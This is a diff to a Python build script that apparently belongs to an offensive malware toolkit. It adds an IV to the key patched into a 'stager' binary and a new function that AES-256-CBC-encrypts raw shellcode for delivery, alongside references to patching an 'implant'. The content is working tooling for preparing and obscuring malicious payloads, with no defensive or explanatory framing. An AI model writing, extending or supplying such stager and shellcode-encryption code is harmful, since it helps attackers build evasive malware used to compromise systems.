@@ -119,11 +119,35 @@ def patch_stager(cfg: dict) -> bool:
         err("STAGERCFG magic not found in stager binary.")
         return False
     key = cfg["key"].encode().ljust(32, b'\x00')[:32]
+    iv  = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
     buf = bytearray(data)
     pos = idx + len(magic)
-    buf[pos:pos + 32] = key
+    buf[pos:pos + 32] = key;  pos += 32
+    buf[pos:pos + 16] = iv
     src.write_bytes(bytes(buf))
-    ok(f"Stager key patched  ({src.stat().st_size // 1024} KB)")
+    ok(f"Stager key/IV patched  ({src.stat().st_size // 1024} KB)")
+    return True
+
+
+def encrypt_shellcode_file(input_path: Path, output_path: Path, cfg: dict) -> bool:
+    """AES-256-CBC encrypt a raw shellcode file using the build config key/IV."""
+    section("Encrypt Shellcode")
+    if not input_path.exists():
+        err(f"Input file not found: {input_path}")
+        return False
+    try:
+        from Crypto.Cipher import AES
+        from Crypto.Util.Padding import pad as pkcs7_pad
+    except ImportError:
+        err("pycryptodome not installed.  Run: pip install pycryptodome")
+        return False
+    key = cfg["key"].encode().ljust(32, b'\x00')[:32]
+    iv  = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
+    raw = input_path.read_bytes()
+    enc = AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(raw, AES.block_size))
+    output_path.parent.mkdir(parents=True, exist_ok=True)
+    output_path.write_bytes(enc)
+    ok(f"{output_path}  ({len(raw):,} bytes → {len(enc):,} bytes encrypted)")
     return True
 
 def patch_implant(cfg: dict) -> bool:
